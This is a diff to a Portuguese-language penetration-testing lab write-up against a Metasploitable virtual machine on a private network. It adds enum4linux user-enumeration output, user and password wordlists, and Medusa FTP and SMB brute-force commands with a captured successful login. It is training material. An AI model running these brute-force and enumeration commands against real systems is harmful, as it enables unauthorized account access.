@@ -136,7 +136,7 @@ Ataque de força bruta no FTP com Medusa
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
-Saída do comando:
+Saída do comando (resumida):
 ```bash
 ┌──(gleiciane㉿Kali)-[~]
 └─$ medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
@@ -219,14 +219,90 @@ Enumerar usuários e salvar saída (`enumeração de usuários.PNG`):
 ```bash
 enum4linux -a 192.168.56.101 | tee enum_users.txt
 ```
+Saída do comando:
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ enum4linux -a 192.168.56.101 | tee enum_users.txt
+Starting enum4linux v0.9.1 ( http://labs.portcullis.co.uk/application/enum4linux/ ) on Tue Dec 15 03:45:55 2026
+
+ =========================================( Target Information )=========================================
+Target .............. 192.168.56.101
+RID Range ........... 500-550,1000-1050
+Username ............ ''
+Password ............ ''
+Known Usernames .. administrator, guest, krbtgt, domain admins, root, bin, none
+
+ ===================================( Enumerating Workgroup/Domain on 192.168.56.101 )===================================
+[+] Got domain/workgroup name: WORKGROUP
+
+ ===================================( Nbtstat Information for 192.168.56.101 )===================================
+Looking up status of 192.168.56.101
+	METASPLOITABLE  <00> -         B <ACTIVE>  Workstation Service
+	METASPLOITABLE  <03> -         B <ACTIVE>  Messenger Service
+	METASPLOITABLE  <20> -         B <ACTIVE>  File Server Service
+	..__MSBROWSE__. <01> - <GROUP> B <ACTIVE>  Master Browser
+	WORKGROUP       <00> - <GROUP> B <ACTIVE>  Domain/Workgroup Name
+	WORKGROUP       <1d> - <ACTIVE>  B <ACTIVE>  Master Browser
+	WORKGROUP       <1e> - <GROUP> B <ACTIVE>  Browser Service Elections
+
+	MAC Address = 00-00-00-00-00-00
+
+ =======================================( Session Check on 192.168.56.101 )=======================================
+```
 
 Visualizar arquivo de enumeração (`Visualizando arquivo criado com a saída da enumeração.PNG`):
 ```bash
 less enum_users.txt
 ```
+Saída do comando:
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ less enum_users.txt
+"enum_users.txt" may be a binary file. See it anyway?
+```
 
-Criando wordlists para SMB
+Lista de usuários encontrados na enumeração:
+```text
+user:[games] rid:[0x3f2]
+user:[nobody] rid:[0x1f5]
+user:[bind] rid:[0x4ba]
+user:[proxy] rid:[0x402]
+user:[syslog] rid:[0x4b4]
+user:[user] rid:[0xbba]
+user:[www-data] rid:[0x42a]
+user:[root] rid:[0x3e8]
+user:[news] rid:[0x3fa]
+user:[postgres] rid:[0x4c0]
+user:[bin] rid:[0x3ec]
+user:[mail] rid:[0x3f8]
+user:[distccd] rid:[0x4c6]
+user:[proftpd] rid:[0x4ca]
+user:[dhcp] rid:[0x4b2]
+user:[daemon] rid:[0x3ea]
+user:[sshd] rid:[0x4b8]
+user:[man] rid:[0x3f4]
+user:[lp] rid:[0x3f6]
+user:[mysql] rid:[0x4c2]
+user:[gnats] rid:[0x43a]
+user:[libuuid] rid:[0x4b0]
+user:[backup] rid:[0x42c]
+user:[msfadmin] rid:[0xbb8]
+user:[telnetd] rid:[0x4c8]
+user:[sys] rid:[0x3ee]
+user:[klog] rid:[0x4b6]
+user:[postfix] rid:[0x4bc]
+user:[service] rid:[0xbbc]
+user:[list] rid:[0x434]
+user:[irc] rid:[0x436]
+user:[ftp] rid:[0x4be]
+user:[tomcat55] rid:[0x4c4]
+user:[sync] rid:[0x3f0]
+user:[uucp] rid:[0x3fc]
+ESC[34m ======================================( ESC[0mESC[32mShare Enumeration on 192.168.56.101ESC[
+:
+```
 
+Criando wordlists para SMB com base nos usuários encontrados
 ```bash
 echo -e "user\nroot\nbackup\nmsfadmin\ngames\nsshd\nsyslog" > smb_usuários.txt
 echo -e "123456\npassword\nadmin\nWelcome123\nmsfadmin" > smb_senhas.txt
@@ -243,6 +319,13 @@ Saída do comando:
 Ataque de força bruta no SMB com Medusa (`encontrando senhas smb.PNG`):
 ```bash
 medusa -h 192.168.56.101 -U smb_usuários.txt -P smb_senhas.txt -M smbnt -t 2 -T 50
+```
+Saída do comando (resumida):
+```bash
+┌──(gleiciane㉿Kali)-[~]
+└─$ medusa -h 192.168.56.101 -U smb_usuários.txt -P smb_senhas.txt -M smbnt -t 2 -T 50
+Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.net>
+2026-12-15 04:14:58 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
 ```
 
 Listar compartilhamentos SMB com as credenciais encontradas (`Acesso smb bem sucedido.PNG`):
